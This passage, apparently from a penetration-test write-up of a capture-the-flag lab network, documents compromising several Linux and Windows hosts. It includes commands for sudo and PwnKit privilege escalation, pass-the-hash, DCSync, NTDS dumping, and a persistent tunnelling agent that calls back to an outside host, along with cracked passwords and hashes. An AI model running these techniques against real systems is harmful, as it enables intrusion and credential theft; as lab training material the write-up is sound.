+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-sSI</span> <span class="hljs-string">&#x27;http://172.16.1.17:10000/&#x27;</span>
+<span class="hljs-comment"># Browser: log in as admin, check Webmin Command Shell, then `id`.</span></code></pre></div>
+<p><strong>Root flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p><strong>Caution:</strong> The PCAP also contained older <code>172.16.88.x</code> addresses. Those were <strong>historical packet endpoints</strong>; they did not justify treating <code>172.16.88.0/24</code> as a live, newly authorized subnet.</p>
+<hr>
+<h2 id="6-dante-nix04-blog-sql-injection-and-sudo-bypass"><a href="#6-dante-nix04-blog-sql-injection-and-sudo-bypass">6. DANTE-NIX04: blog SQL injection and sudo bypass</a></h2>
+<p><strong>Target:</strong> <code>172.16.1.12</code>. <strong>Flags:</strong> SQLi + user + root.</p>
+<h3 id="61-appgini-blog-and-sql-injection"><a href="#61-appgini-blog-and-sql-injection">6.1 AppGini blog and SQL injection</a></h3>
+<p>An AppGini-backed site offered a blog/forum application. A SQL injection was used to enumerate application data, including an MD5 password hash for <strong>Ben</strong>. The exact injectable parameter and full SQLMap invocation are absent from the saved transcript, so no invented vulnerable URL is supplied here.</p>
+<p>The relevant investigative sequence was:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-i</span> <span class="hljs-string">&#x27;http://172.16.1.12/&#x27;</span>
+<span class="hljs-comment"># Identify the AppGini login/blog endpoints and test the actual observed parameter.</span>
+<span class="hljs-comment"># Export the MD5 hash from the demonstrated SQL injection.</span></code></pre></div>
+<p>Recovered MD5:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>442179ad1de9c25593cabf625c0badb7</code></pre></div>
+<p>The plaintext was <strong><code>Welcometomyblog</code></strong>, and it subsequently authenticated Linux SSH as <code>ben</code>. This makes the application-to-OS credential reuse independently meaningful.</p>
+<p><strong>Application SQL injection flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="62-bens-ssh-account"><a href="#62-bens-ssh-account">6.2 Ben&#39;s SSH account</a></h3>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ssh ben@172.16.1.12
+<span class="hljs-comment"># Password: Welcometomyblog</span>
+<span class="hljs-built_in">id</span></code></pre></div>
+<p><strong>Ben flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="63-sudo-uid--1-bypass-cve-2019-14287"><a href="#63-sudo-uid--1-bypass-cve-2019-14287">6.3 sudo UID <code>-1</code> bypass (CVE-2019-14287)</a></h3>
+<p>The checkpoint records the successful sudo escalation using a negative user ID:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">sudo</span> <span class="hljs-attr">-l</span>
+<span class="hljs-built_in">sudo</span> <span class="hljs-attr">-u</span>#-1 /bin/bash
+<span class="hljs-built_in">id</span></code></pre></div>
+<p>The vulnerability arises in older sudo configurations with a restrictive <code>Runas</code> list that unexpectedly accepts the numeric <code>-1</code> UID. The result was a root context despite an intended exclusion. <strong>Do not assume the bypass works on patched sudo or without the prerequisite sudoers permission.</strong></p>
+<p><strong>Root flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p>A root-password hash recovered from NIX04 later provided the <strong>Julian</strong> password (<code>manchesterunited</code>) used to access ADMIN-NIX05 and NIX06. That cross-host dependency was discovered later; it was not the NIX04 privilege-escalation mechanism.</p>
+<hr>
+<h2 id="7-dante-ws01-forum-upload-and-druva-insync"><a href="#7-dante-ws01-forum-upload-and-druva-insync">7. DANTE-WS01: forum upload and Druva inSync</a></h2>
+<p><strong>Target:</strong> <code>172.16.1.13</code>. <strong>Flags:</strong> Gerald + SYSTEM.</p>
+<h3 id="71-xampp-forum-foothold"><a href="#71-xampp-forum-foothold">7.1 XAMPP forum foothold</a></h3>
+<p>Port 80 hosted an XAMPP application at <code>/discuss</code>. The application&#39;s <code>admin:admin</code> account was valid and enabled a PHP upload route. The resulting server-side PHP execution provided a Windows shell associated with user <code>gerald</code>.</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-i</span> <span class="hljs-string">&#x27;http://172.16.1.13/discuss/&#x27;</span>
+<span class="hljs-comment"># Authenticated forum upload step was completed through the web interface.</span>
+<span class="hljs-comment"># After the PHP callback:</span>
+<span class="hljs-comment">#   whoami</span>
+<span class="hljs-comment">#   hostname</span>
+<span class="hljs-comment">#   whoami /priv</span></code></pre></div>
+<p><strong>Gerald flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p>The checkpoint also records an autologon/LSA credential <code>gerald:SomeoneSaveMe98</code>, but this credential was <strong>recovered</strong>, not specifically proved by that alone to have been used for the web upload.</p>
+<h3 id="72-system-via-vulnerable-druva-insync-service"><a href="#72-system-via-vulnerable-druva-insync-service">7.2 SYSTEM via vulnerable Druva inSync service</a></h3>
+<p>Local Windows service enumeration discovered a Druva inSync component affected by <strong>CVE-2020-5752</strong>, which exposed a route to run code as <strong>NT AUTHORITY\SYSTEM</strong>. The exact exploit script invocation isn&#39;t present in the saved session and should not be replaced with an untested payload.</p>
+<p>Representative local checks:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>hostname
+whoami /priv
+<span class="hljs-built_in">Get-CimInstance</span> Win32_Service | <span class="hljs-built_in">Where-Object</span> { <span class="hljs-variable">$_</span>.Name <span class="hljs-operator">-match</span> <span class="hljs-string">&#x27;Druva|inSync&#x27;</span> <span class="hljs-operator">-or</span> <span class="hljs-variable">$_</span>.DisplayName <span class="hljs-operator">-match</span> <span class="hljs-string">&#x27;Druva|inSync&#x27;</span> } |
+    <span class="hljs-built_in">Select-Object</span> Name,DisplayName,StartName,PathName,State</code></pre></div>
+<p><strong>SYSTEM flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="73-post-exploitation-sam-and-pass-the-hash-proof"><a href="#73-post-exploitation-sam-and-pass-the-hash-proof">7.3 Post-exploitation SAM and pass-the-hash proof</a></h3>
+<p>WS01&#39;s local Administrator NTLM hash was recovered:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>d0629f5539666892bf9ba4b34daa434c</code></pre></div>
+<p>The recorded, successful external proof used:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>impacket-smbclient <span class="hljs-attr">-hashes</span> :d0629f5539666892bf9ba4b34daa434c \
+  Administrator@172.16.1.13
+
+impacket-psexec <span class="hljs-attr">-hashes</span> :d0629f5539666892bf9ba4b34daa434c \
+  Administrator@172.16.1.13</code></pre></div>
+<p><code>psexec</code> established SYSTEM execution. <code>wmiexec</code> timed out over DCOM/RPC; that failure did not invalidate the working SMB credential. The recovered hash was later rejected on unrelated Windows hosts.</p>
+<hr>
+<h2 id="8-dante-ws03-unrestricted-upload-and-godpotato"><a href="#8-dante-ws03-unrestricted-upload-and-godpotato">8. DANTE-WS03: unrestricted upload and GodPotato</a></h2>
+<p><strong>Target:</strong> <code>172.16.1.102</code>. <strong>Flags:</strong> Blake + Administrator/SYSTEM.</p>
+<p>The marriage registration website accepted a PHP file uploaded through its <strong>groom image</strong> feature. The uploaded file executed in the web context and returned a shell as local user <code>blake</code>.</p>
+<p><strong>User flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p>Post-exploitation checks showed:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>whoami
+whoami /priv</code></pre></div>
+<p>The account had <code>SeImpersonatePrivilege: Enabled</code>, allowing token impersonation through a suitable privileged-service interaction. The actual test used the <strong>GodPotato-NET4</strong> implementation copied to:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>C:\Users\Public\gp.exe</code></pre></div>
+<p>Historical transfer used a Python HTTP file server on Kali (or the WEB-NIX01 relay), then a PowerShell download. For any reproduction, <strong>start the server before attempting the download</strong>:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-comment"># Kali: directory containing the authorized-lab executable</span>
+python3 <span class="hljs-attr">-m</span> http.server 8002 <span class="hljs-attr">--bind</span> 0.0.0.0 <span class="hljs-attr">--directory</span> /tmp/tools</code></pre></div>
+<p>The copied file was 57,344 bytes. Executing the GodPotato PoC under the vulnerable service-user context yielded SYSTEM and the second flag. Exact command arguments were not preserved.</p>
+<p><strong>SYSTEM flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p>This technique relies on the <em>actual</em> token privilege, not simply knowing that a Windows box is old.</p>
+<hr>
+<h2 id="9-dante-dc01-ms17-010-domain-discovery-and-backups"><a href="#9-dante-dc01-ms17-010-domain-discovery-and-backups">9. DANTE-DC01: MS17-010, domain discovery and backups</a></h2>
+<p><strong>Target:</strong> <code>172.16.1.20</code>; Windows Server 2012 R2, domain <code>DANTE.local</code>. <strong>Flags:</strong> Katwamba desktop and AD attribute.</p>
+<h3 id="91-smbv1-exploit-to-system"><a href="#91-smbv1-exploit-to-system">9.1 SMBv1 exploit to SYSTEM</a></h3>
+<p>Services 53, 88, 389, 445, 464, 636, 3268, 3269, 5985 and 9389 identified a DC. The recorded successful access route was <strong>MS17-010</strong> using a modified Python 2 script based on the <code>worawit/MS17-010</code> project, saved as:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>~/htb-recon/MS17-010/zzz_dc01.py</code></pre></div>
+<p>The modified script&#39;s <code>smb_pwn()</code> post-exploitation component was configured to execute a PowerShell callback; the host-side reverse shell was routed through WEB-NIX01. The original edited script was about 43 KB and 1,079 lines. <strong>The full verified payload bytes are not preserved in the checkpoint</strong>, so a generic invocation alone is not a guaranteed working reproduction.</p>
+<p>Useful preserved reconnaissance and verification:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">cd</span> ~/htb-recon/MS17-010
+python2 <span class="hljs-attr">-c</span> <span class="hljs-string">&#x27;import impacket; print(&quot;Impacket available&quot;)&#x27;</span>
+grep <span class="hljs-attr">-nE</span> <span class="hljs-string">&#x27;def smb_pwn|def service_exec|def exploit&#x27;</span> zzz_dc01.py
+<span class="hljs-comment"># Actual modified exploit had a target argument and a configured payload.</span></code></pre></div>
+<p>The resultant shell verified:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>hostname
+whoami
+<span class="hljs-comment"># DANTE-DC01</span>
+<span class="hljs-comment"># nt authority\system</span></code></pre></div>
+<h3 id="92-two-domain-flags"><a href="#92-two-domain-flags">9.2 Two domain flags</a></h3>
+<p>The user flag was on Katwamba&#39;s desktop:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">Get-Content</span> <span class="hljs-string">&#x27;C:\Users\katwamba\Desktop\flag.txt&#x27;</span></code></pre></div>
+<p><strong>Katwamba flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p>Directory enumeration revealed an additional flag in the <strong>Info</strong> property of AD account <code>mrb3n</code>:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">Import-Module</span> ActiveDirectory
+<span class="hljs-built_in">Get-ADUser</span> mrb3n <span class="hljs-literal">-Properties</span> Info,Description | <span class="hljs-built_in">Select-Object</span> SamAccountName,Info,Description</code></pre></div>
+<p><strong>AD account flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="93-export-the-domain-database-and-crack-a-useful-account"><a href="#93-export-the-domain-database-and-crack-a-useful-account">9.3 Export the domain database and crack a useful account</a></h3>
+<p>A SYSTEM shell created an NTDS Install From Media backup:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ntdsutil.exe <span class="hljs-string">&quot;activate instance ntds&quot;</span> <span class="hljs-string">&quot;ifm&quot;</span> <span class="hljs-string">&quot;create full C:\Windows\Temp\dante-ifm&quot;</span> quit quit</code></pre></div>
+<p>The recovered files included <code>ntds.dit</code>, <code>SYSTEM</code> and <code>SECURITY</code>. They were archived and transmitted using the WEB-NIX01 pivot as a file relay, then analyzed offline on Kali:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>impacket-secretsdump \
+  <span class="hljs-attr">-ntds</span> <span class="hljs-string">&#x27;/tmp/dante-ifm/Active Directory/ntds.dit&#x27;</span> \
+  <span class="hljs-attr">-system</span> <span class="hljs-string">&#x27;/tmp/dante-ifm/registry/SYSTEM&#x27;</span> \
+  <span class="hljs-attr">-security</span> <span class="hljs-string">&#x27;/tmp/dante-ifm/registry/SECURITY&#x27;</span> LOCAL
+
+john <span class="hljs-attr">--format</span>=NT <span class="hljs-attr">--wordlist</span>=/usr/share/wordlists/rockyou.txt /tmp/dante-domain.hashes
+john <span class="hljs-attr">--show</span> <span class="hljs-attr">--format</span>=NT /tmp/dante-domain.hashes</code></pre></div>
+<p>One independently cracked account was <code>mrb3n:Welcome1</code>. A separate <code>katwamba</code> domain password <code>DishonestSupermanDiablo5679</code> was recovered from an LSA DefaultPassword secret and checked against the NTLM hash.</p>
+<p><strong>Important:</strong> this DC&#39;s domain dump did not establish a trust with <code>DANTE.ADMIN</code>; we did not use its hashes as if they automatically authenticated to DC02.</p>
+<h3 id="94-recover-the-employee-backup-workbook"><a href="#94-recover-the-employee-backup-workbook">9.4 Recover the employee backup workbook</a></h3>
+<p>Katwamba&#39;s desktop contained:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>C:\Users\katwamba\Desktop\employee_backup.xlsx</code></pre></div>
+<p>The workbook was transferred through the existing pivot to Kali (<code>/tmp/employee_backup.xlsx</code>) and parsed as a spreadsheet. One historically important row was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>jbercov | 4567Holiday1</code></pre></div>
+<p>The password in this row was outdated, but the <strong>username</strong> was later used to obtain an AS-REP from <code>DANTE.ADMIN</code>.</p>
+<p>Other significant historical rows included <code>plongbottom:PowerfixSaturdayClub777</code>, ultimately proven valid on NIX06. Merely appearing in an old workbook did not imply validity everywhere.</p>
+<h3 id="95-browser-history-reveals-the-administrative-subnet"><a href="#95-browser-history-reveals-the-administrative-subnet">9.5 Browser history reveals the administrative subnet</a></h3>
+<p>The Firefox history database in the Katwamba profile was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>C:\Users\katwamba\AppData\Roaming\Mozilla\Firefox\Profiles\6o1ryota.default-release\places.sqlite</code></pre></div>
+<p>After copying it to Kali:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>sqlite3 places.sqlite \
+  <span class="hljs-string">&#x27;SELECT url,title FROM moz_places WHERE url LIKE &quot;%172.16.2.%&quot;;&#x27;</span></code></pre></div>
+<p>It contained:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>2020-09-29 18:53:50 | http://172.16.2.101:8000/test.html | The Admin Subnet</code></pre></div>
+<p>This is the <strong>in-lab provenance</strong> of our administrative-network clue. Later, DC02 Administrator&#39;s desktop <code>Note.txt</code> confirmed that discovering the subnet from DC01 browser history was intended.</p>
+<hr>
+<h2 id="10-dante-ws02-windows-service-misconfiguration"><a href="#10-dante-ws02-windows-service-misconfiguration">10. DANTE-WS02: Windows service misconfiguration</a></h2>
+<p><strong>Target:</strong> <code>172.16.1.101</code>. <strong>Flags:</strong> user + privileged.</p>
+<p>Initial scans showed FileZilla Server 0.9.60 beta (<code>21</code>), Windows RPC/SMB (<code>135,139,445</code>) and WinRM (<code>5985</code>). Null/anonymous RPC, anonymous FTP and reuse of WS01/WS03 Administrator hashes failed. WS02 was initially one of the difficult remaining targets.</p>
+<p>The later October 23 session confirms that <strong>both flags were recovered</strong>, and that elevated command execution was achieved by reconfiguring the Windows service <strong><code>IObitUnSvr</code></strong>. The service start attempt returned Windows error <strong>1053</strong>, but the attacker-controlled command had already run and written a proof/flag file. The precise <strong>initial Windows login source, username/password, service DACL evidence, and original <code>sc config</code> payload</strong> were not preserved in the accessible transcript. Rather than invent them, the steps below show the verification points a reproducible report should contain.</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-comment"># Run from the actual authenticated WS02 command context:</span>
+hostname
+whoami /all
+sc.exe qc IObitUnSvr
+sc.exe sdshow IObitUnSvr
+<span class="hljs-built_in">Get-CimInstance</span> Win32_Service <span class="hljs-literal">-Filter</span> <span class="hljs-string">&quot;Name=&#x27;IObitUnSvr&#x27;&quot;</span> |
+  <span class="hljs-built_in">Select-Object</span> Name,StartName,PathName,State</code></pre></div>
+<p>If the authenticated non-admin principal has <code>SERVICE_CHANGE_CONFIG</code>, the service executable path can be changed to a controlled command. Successful elevated execution can occur even if Windows later reports a service timeout / <strong>1053</strong> because the payload is not a conventional long-running Windows service. The actual successful run was confirmed by its output file; the return code alone was misleading.</p>
+<p><strong>WS02 user flag:</strong> <code>DANTE{REDACTED}</code><br><strong>WS02 privileged flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p><strong>Evidence limitation:</strong> Exact flag paths and the initial credential recovery mechanism are not available. This is a documented successful technique, <strong>not</strong> a fabricated byte-for-byte replay.</p>
+<hr>
+<h2 id="11-second-subnet-dante-dc02-and-separate-ad-domain"><a href="#11-second-subnet-dante-dc02-and-separate-ad-domain">11. Second subnet: DANTE-DC02 and separate AD domain</a></h2>
+<p><strong>Target:</strong> <code>172.16.2.5</code>, Windows Server 2019, domain <code>DANTE.ADMIN</code>. <strong>Flags:</strong> user + Domain Administrator.</p>
+<p>This chapter is based on the independent, longer <code>DANTE-DC02.md</code> session writeup.</p>
+<h3 id="111-set-up-the-second-pivot"><a href="#111-set-up-the-second-pivot">11.1 Set up the second pivot</a></h3>
+<p>DC01 could reach DC02 even when Kali&#39;s first tunnel could not reach all administrative hosts. A second Ligolo agent on DC01 connected back to Kali; its tunnel interface was <code>dante2</code>:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">sudo</span> ip route replace 172.16.2.5/32 dev dante2
+ip route get 172.16.2.5
+nc <span class="hljs-attr">-nvz</span> <span class="hljs-attr">-w</span> 5 172.16.2.5 5985
+nxc smb 172.16.2.5
+ldapsearch <span class="hljs-attr">-x</span> <span class="hljs-attr">-H</span> ldap://172.16.2.5 <span class="hljs-attr">-s</span> base <span class="hljs-attr">-b</span> <span class="hljs-string">&#x27;&#x27;</span> defaultNamingContext dnsHostName</code></pre></div>
+<p><code>DANTE.ADMIN</code> was a distinct directory tree from <code>DANTE.local</code>. Anonymous RootDSE was readable, but ordinary anonymous share/RID enumeration did not yield access.</p>
+<h3 id="112-as-rep-roasting-with-a-username-from-the-backup"><a href="#112-as-rep-roasting-with-a-username-from-the-backup">11.2 AS-REP roasting with a username from the backup</a></h3>
+<p>The DC01 workbook listed <strong><code>jbercov</code></strong> with an obsolete employee password. Testing the username for missing Kerberos preauthentication returned a roastable AS-REP:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>impacket-GetNPUsers <span class="hljs-string">&#x27;DANTE.ADMIN/&#x27;</span> \
+  <span class="hljs-attr">-dc-ip</span> 172.16.2.5 \
+  <span class="hljs-attr">-usersfile</span> ~/dante-restart/admin-network/users.txt \
+  <span class="hljs-attr">-no-pass</span> <span class="hljs-attr">-format</span> hashcat \
+  <span class="hljs-attr">-outputfile</span> ~/dante-restart/admin-network/asrep.hashes
+
+john <span class="hljs-attr">--format</span>=krb5asrep \
+  <span class="hljs-attr">--wordlist</span>=/usr/share/wordlists/rockyou.txt \
+  ~/dante-restart/admin-network/asrep.hashes
+john <span class="hljs-attr">--show</span> <span class="hljs-attr">--format</span>=krb5asrep ~/dante-restart/admin-network/asrep.hashes</code></pre></div>
+<p>Observed crack:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>myspace7 ($krb5asrep$23$jbercov@DANTE.ADMIN)
+1 password hash cracked, 0 left</code></pre></div>
+<h3 id="113-winrm-user-shell-and-ad-acl-discovery"><a href="#113-winrm-user-shell-and-ad-acl-discovery">11.3 WinRM user shell and AD ACL discovery</a></h3>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>nxc winrm 172.16.2.5 <span class="hljs-attr">-d</span> DANTE.ADMIN <span class="hljs-attr">-u</span> jbercov <span class="hljs-attr">-p</span> <span class="hljs-string">&#x27;myspace7&#x27;</span>
+evil-winrm <span class="hljs-attr">-i</span> 172.16.2.5 <span class="hljs-attr">-u</span> jbercov <span class="hljs-attr">-p</span> <span class="hljs-string">&#x27;myspace7&#x27;</span></code></pre></div>
+<p>The session authenticated as <code>DANTE\jbercov</code>, a non-Domain-Admin account with Remote Management Users membership. The first flag was at:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">Get-Content</span> C:\Users\jbercov\Desktop\flag.txt</code></pre></div>
+<p><strong>User flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p>ACL enumeration disclosed <code>jbercov</code> was granted directory replication extended rights on the domain root (including the <code>Replicating Directory Changes</code>, <code>All</code>, and <code>Filtered Set</code> rights):</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>(<span class="hljs-built_in">Get-Acl</span> <span class="hljs-string">&#x27;AD:\DC=DANTE,DC=ADMIN&#x27;</span>).Access |
+  <span class="hljs-built_in">Where-Object</span> { <span class="hljs-variable">$_</span>.IdentityReference <span class="hljs-operator">-match</span> <span class="hljs-string">&#x27;jbercov&#x27;</span> } |
+  <span class="hljs-built_in">Select-Object</span> IdentityReference,ActiveDirectoryRights,ObjectType,AccessControlType</code></pre></div>
+<p>This is an unsafe <strong>DCSync</strong> delegation, despite the ordinary user&#39;s group membership.</p>
+<h3 id="114-dcsync-and-administrator-pass-the-hash"><a href="#114-dcsync-and-administrator-pass-the-hash">11.4 DCSync and Administrator pass-the-hash</a></h3>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>impacket-secretsdump <span class="hljs-attr">-just-dc-user</span> Administrator \
+  <span class="hljs-attr">-dc-ip</span> 172.16.2.5 \
+  <span class="hljs-string">&#x27;DANTE.ADMIN/jbercov:myspace7@172.16.2.5&#x27;</span></code></pre></div>
+<p>Recovered Administrator NTLM:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>4c827b7074e99eefd49d05872185f7f8</code></pre></div>
+<p>Use <strong>only the NT component</strong> with Evil-WinRM <code>-H</code>, not <code>LM:NT</code>:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>evil-winrm <span class="hljs-attr">-i</span> 172.16.2.5 <span class="hljs-attr">-u</span> Administrator \
+  <span class="hljs-attr">-H</span> <span class="hljs-string">&#x27;4c827b7074e99eefd49d05872185f7f8&#x27;</span></code></pre></div>
+<p><code>whoami /groups</code> confirmed Domain Admin / Enterprise Admin membership. The second flag:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">Get-Content</span> C:\Users\Administrator\Desktop\flag.txt</code></pre></div>
+<p><strong>Administrator flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="115-preserve-a-stable-third-ligolo-agent-on-dc02"><a href="#115-preserve-a-stable-third-ligolo-agent-on-dc02">11.5 Preserve a stable third Ligolo agent on DC02</a></h3>
+<p>One attempt to run the Ligolo agent inside a WinRM interactive session dropped unexpectedly. On DC02, the stable approach was a Windows Scheduled Task executing the agent as <code>SYSTEM</code>:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-variable">$exe</span> = <span class="hljs-string">&#x27;C:\Users\Public\ligolo-agent.exe&#x27;</span>
+<span class="hljs-variable">$fp</span>  = <span class="hljs-string">&#x27;7F3AF4444625BD189208A72428DF5EFB6EED788DA0AEF3B612EF5E3B10CCA6D6&#x27;</span>
+<span class="hljs-variable">$task</span> = <span class="hljs-string">&#x27;DanteLab-Ligolo-DC02&#x27;</span>
+<span class="hljs-variable">$action</span> = <span class="hljs-built_in">New-ScheduledTaskAction</span> <span class="hljs-literal">-Execute</span> <span class="hljs-variable">$exe</span> <span class="hljs-literal">-Argument</span> <span class="hljs-string">&quot;-connect 10.10.16.53:11601 -accept-fingerprint <span class="hljs-variable">$fp</span>&quot;</span>
+<span class="hljs-variable">$principal</span> = <span class="hljs-built_in">New-ScheduledTaskPrincipal</span> <span class="hljs-literal">-UserId</span> <span class="hljs-string">&#x27;SYSTEM&#x27;</span> <span class="hljs-literal">-LogonType</span> ServiceAccount <span class="hljs-literal">-RunLevel</span> Highest
+<span class="hljs-built_in">Register-ScheduledTask</span> <span class="hljs-literal">-TaskName</span> <span class="hljs-variable">$task</span> <span class="hljs-literal">-Action</span> <span class="hljs-variable">$action</span> <span class="hljs-literal">-Principal</span> <span class="hljs-variable">$principal</span> <span class="hljs-literal">-Force</span> | <span class="hljs-built_in">Out-Null</span>
+<span class="hljs-built_in">Start-ScheduledTask</span> <span class="hljs-literal">-TaskName</span> <span class="hljs-variable">$task</span>
+<span class="hljs-built_in">Get-ScheduledTask</span> <span class="hljs-literal">-TaskName</span> <span class="hljs-variable">$task</span> | <span class="hljs-built_in">Select-Object</span> TaskName,State</code></pre></div>
+<p>On Kali, the selected <code>dante3</code> tunnel and host-specific route provided reachability to NIX05:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">sudo</span> ip route replace 172.16.2.101/32 dev dante3
+ip route get 172.16.2.101
+nc <span class="hljs-attr">-nvz</span> <span class="hljs-attr">-w</span> 5 172.16.2.101 22</code></pre></div>
+<p>The proxy process sometimes complained it lacked permission to add routes; Kali&#39;s manually configured route succeeded once the TUN interface and agent were active. Only one tunnel process should own a given TUN device at a time.</p>
+<hr>
+<h2 id="12-dante-admin-nix05-ssh-and-pwnkit"><a href="#12-dante-admin-nix05-ssh-and-pwnkit">12. DANTE-ADMIN-NIX05: SSH and PwnKit</a></h2>
+<p><strong>Target:</strong> <code>172.16.2.101</code>, Ubuntu 20.04. <strong>Recovered flag:</strong> root.</p>
+<h3 id="121-working-julian-credential"><a href="#121-working-julian-credential">12.1 Working Julian credential</a></h3>
+<p>The earlier NIX04 compromise had exposed a shadow password hash for <code>julian</code>, whose recovered plaintext was <code>manchesterunited</code>. We then validated the credential on NIX05:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ssh julian@172.16.2.101
+<span class="hljs-comment"># Password: manchesterunited</span>
+hostname
+<span class="hljs-built_in">id</span>
+<span class="hljs-built_in">sudo</span> <span class="hljs-attr">-n</span> <span class="hljs-attr">-l</span></code></pre></div>
+<p>The account was <code>uid=1001(julian)</code> and did not have sudo access.</p>
+<h3 id="122-privilege-escalation-choices"><a href="#122-privilege-escalation-choices">12.2 Privilege escalation choices</a></h3>
+<p>Enumeration found <code>/usr/sbin/readfile</code>, a custom setuid/setgid root binary with a stack overflow. Static analysis found <code>strcpy(argv[1])</code> into an 80-byte buffer, <code>setresuid(0,0,0)</code>, a saved return-address offset of <strong>88 bytes</strong>, and dangerous SUID behavior. However, <strong>we did not complete this box by exploiting that buffer overflow</strong>.</p>
+<p>The independently verified successful technique was <strong>PwnKit (CVE-2021-4034)</strong>: installed <code>policykit-1</code> was <code>0.105-26ubuntu1</code>, predating the Focal patched release. We compiled and copied <code>berdav/CVE-2021-4034</code>:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-comment"># Kali: clone and package the tool</span>
+<span class="hljs-built_in">cd</span> /tmp
+git <span class="hljs-built_in">clone</span> https://github.com/berdav/CVE-2021-4034.git dante-pwnkit
+tar czf /tmp/dante-pwnkit.tar.gz <span class="hljs-attr">-C</span> /tmp dante-pwnkit
+scp /tmp/dante-pwnkit.tar.gz julian@172.16.2.101:/tmp/
+
+<span class="hljs-comment"># On NIX05:</span>
+<span class="hljs-built_in">cd</span> /tmp
+tar xzf dante-pwnkit.tar.gz
+<span class="hljs-built_in">cd</span> dante-pwnkit
+make
+./cve-2021-4034
+<span class="hljs-built_in">id</span>
+<span class="hljs-built_in">cat</span> /root/flag.txt</code></pre></div>
+<p><code>id</code> printed <code>uid=0(root)</code> after the PoC.</p>
+<p><strong>Root flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p>The vulnerable readfile binary was real, but <strong>the completed root shell came from PwnKit</strong>. A faithful report must not conflate those methods.</p>
+<hr>
